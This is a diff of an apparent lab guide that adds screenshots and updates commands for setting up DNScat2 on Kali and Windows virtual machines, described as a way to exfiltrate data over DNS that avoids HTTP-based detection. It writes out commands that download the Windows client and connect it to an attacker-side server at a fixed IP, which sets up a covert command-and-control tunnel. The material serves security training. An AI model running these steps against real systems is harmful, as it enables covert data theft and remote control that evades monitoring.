@@ -30,12 +30,26 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 ### ⚡Setting up DNScat2 on Kali and Windows⚡
 * **KALI VM**: Download DNScat2 with the following command:
    * `sudo apt install dnscat2`
+<img width="515" height="254" alt="image" src="https://github.com/user-attachments/assets/b624c99f-f447-4dc6-85e7-633cb5448621" />
+
+***
 
 * **KALI VM**: Start the DNScat2 Server. Keep a note of the secret key it generates because you will need it for the client server.
-   * `sudo ruby dnscat2.rb --no-cache`
+   * `sudo dnscat2-server`
+
+***
+
+<img width="894" height="390" alt="image" src="https://github.com/user-attachments/assets/67978f32-141e-4bb2-9441-d5c6594301c2" />
+
+***
+
 
 * **Windows VM**: Download DNScat2 using PowerShell and the following command: 
    * `Invoke-WebRequest -Uri "https://downloads.skullsecurity.org/dnscat2/dnscat2-v0.07-client-win32.zip" -OutFile "C:\temp\dnscat2.zip"`
+<img width="727" height="166" alt="image" src="https://github.com/user-attachments/assets/5f120986-55d8-40d1-ba12-e9f027c62041" />
+
+***
+
 
 * **Windows VM**: Run dnscat2 on Windows: 
    * `dnscat2.exe --secret=<your_secret_key> 10.0.17.49`
